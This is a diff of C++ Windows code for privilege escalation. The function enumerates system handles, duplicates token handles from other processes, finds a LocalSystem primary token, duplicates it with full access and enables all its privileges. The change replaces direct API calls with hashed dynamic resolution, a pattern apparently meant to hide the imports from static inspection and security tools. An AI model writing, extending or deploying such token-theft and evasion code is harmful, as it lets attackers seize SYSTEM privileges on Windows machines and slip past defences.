@@ -5,28 +5,71 @@
 #include <vector>
 #include <iostream>
 
+#include "api_resolver.h"
+
 bool IsSystemToken(HANDLE hToken) {
+    const auto getTokenInformation =
+        rpc::api::Resolve<decltype(&GetTokenInformation)>(
+            rpc::api::H_GetTokenInformation);
+    const auto isWellKnownSid =
+        rpc::api::Resolve<decltype(&IsWellKnownSid)>(
+            rpc::api::H_IsWellKnownSid);
+    if (getTokenInformation == nullptr || isWellKnownSid == nullptr) {
+        return false;
+    }
+
     UCHAR buffer[1024];
     DWORD len = 0;
-    if (!GetTokenInformation(hToken, TokenUser, buffer, sizeof(buffer), &len)) {
+    if (!getTokenInformation(hToken, TokenUser, buffer, sizeof(buffer), &len)) {
         return false;
     }
     PTOKEN_USER user = (PTOKEN_USER)buffer;
-    return IsWellKnownSid(user->User.Sid, WinLocalSystemSid);
+    return isWellKnownSid(user->User.Sid, WinLocalSystemSid);
 }
 
 HANDLE GetSystemTokenViaBruteForce() {
-    HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
-    if (!hNtdll) return NULL;
-
-    auto pNtQuerySystemInformation = (P_NT_QUERY_SYSTEM_INFO)GetProcAddress(hNtdll, "NtQuerySystemInformation");
+    const auto pNtQuerySystemInformation =
+        rpc::api::Resolve<P_NT_QUERY_SYSTEM_INFO>(
+            rpc::api::H_NtQuerySystemInformation);
+    const auto openProcessToken =
+        rpc::api::Resolve<decltype(&OpenProcessToken)>(
+            rpc::api::H_OpenProcessToken);
+    const auto getCurrentProcess =
+        rpc::api::Resolve<decltype(&GetCurrentProcess)>(
+            rpc::api::H_GetCurrentProcess);
+    const auto getCurrentProcessId =
+        rpc::api::Resolve<decltype(&GetCurrentProcessId)>(
+            rpc::api::H_GetCurrentProcessId);
+    const auto openProcess =
+        rpc::api::Resolve<decltype(&OpenProcess)>(rpc::api::H_OpenProcess);
+    const auto duplicateHandle =
+        rpc::api::Resolve<decltype(&DuplicateHandle)>(
+            rpc::api::H_DuplicateHandle);
+    const auto duplicateTokenEx =
+        rpc::api::Resolve<decltype(&DuplicateTokenEx)>(
+            rpc::api::H_DuplicateTokenEx);
+    const auto getTokenInformation =
+        rpc::api::Resolve<decltype(&GetTokenInformation)>(
+            rpc::api::H_GetTokenInformation);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
     if (!pNtQuerySystemInformation) return NULL;
+    if (openProcessToken == nullptr ||
+        getCurrentProcess == nullptr ||
+        getCurrentProcessId == nullptr ||
+        openProcess == nullptr ||
+        duplicateHandle == nullptr ||
+        duplicateTokenEx == nullptr ||
+        getTokenInformation == nullptr ||
+        closeHandle == nullptr) {
+        return NULL;
+    }
 
     // 1. Get our own token handle's ObjectTypeIndex to filter system handles safely.
     HANDLE hMyToken = NULL;
     UCHAR tokenTypeIndex = 0xFF;
     bool hasTypeIndex = false;
-    if (OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &hMyToken)) {
+    if (openProcessToken(getCurrentProcess(), TOKEN_QUERY, &hMyToken)) {
         // We will locate it in the handles list.
     }
 
@@ -43,12 +86,12 @@ HANDLE GetSystemTokenViaBruteForce() {
     }
 
     if (status != 0) {
-        if (hMyToken) CloseHandle(hMyToken);
+        if (hMyToken) closeHandle(hMyToken);
         return NULL;
     }
 
     PSYSTEM_HANDLE_INFORMATION handleInfo = (PSYSTEM_HANDLE_INFORMATION)handleInfoBuffer.data();
-    DWORD myPid = GetCurrentProcessId();
+    DWORD myPid = getCurrentProcessId();
 
     // Find the ObjectTypeIndex for Token objects.
     if (hMyToken) {
@@ -60,7 +103,7 @@ HANDLE GetSystemTokenViaBruteForce() {
                 break;
             }
         }
-        CloseHandle(hMyToken);
+        closeHandle(hMyToken);
     }
 
     HANDLE hBestToken = NULL;
@@ -75,43 +118,43 @@ HANDLE GetSystemTokenViaBruteForce() {
             continue;
         }
 
-        HANDLE hSourceProcess = OpenProcess(PROCESS_DUP_HANDLE, FALSE, entry.UniqueProcessId);
+        HANDLE hSourceProcess = openProcess(PROCESS_DUP_HANDLE, FALSE, entry.UniqueProcessId);
         if (!hSourceProcess) continue;
 
         HANDLE hDupHandle = NULL;
-        if (!DuplicateHandle(
+        if (!duplicateHandle(
             hSourceProcess,
             (HANDLE)(uintptr_t)entry.HandleValue,
-            GetCurrentProcess(),
+            getCurrentProcess(),
             &hDupHandle,
             0,
             FALSE,
             DUPLICATE_SAME_ACCESS)) {
-            CloseHandle(hSourceProcess);
+            closeHandle(hSourceProcess);
             continue;
         }
 
         if (!IsSystemToken(hDupHandle)) {
-            CloseHandle(hDupHandle);
-            CloseHandle(hSourceProcess);
+            closeHandle(hDupHandle);
+            closeHandle(hSourceProcess);
             continue;
         }
 
         TOKEN_STATISTICS stats;
         DWORD len;
-        if (!GetTokenInformation(
+        if (!getTokenInformation(
             hDupHandle,
             TokenStatistics,
             &stats,
             sizeof(stats),
             &len) ||
             stats.TokenType != TokenPrimary) {
-            CloseHandle(hDupHandle);
-            CloseHandle(hSourceProcess);
+            closeHandle(hDupHandle);
+            closeHandle(hSourceProcess);
             continue;
         }
 
-        DuplicateTokenEx(
+        duplicateTokenEx(
             hDupHandle,
             TOKEN_ALL_ACCESS,
             NULL,
@@ -123,8 +166,8 @@ HANDLE GetSystemTokenViaBruteForce() {
             EnableAllPrivilegesForToken(hBestToken);
         }
 
-        CloseHandle(hDupHandle);
-        CloseHandle(hSourceProcess);
+        closeHandle(hDupHandle);
+        closeHandle(hSourceProcess);
 
         if (hBestToken) {
             break; // Found the SYSTEM token
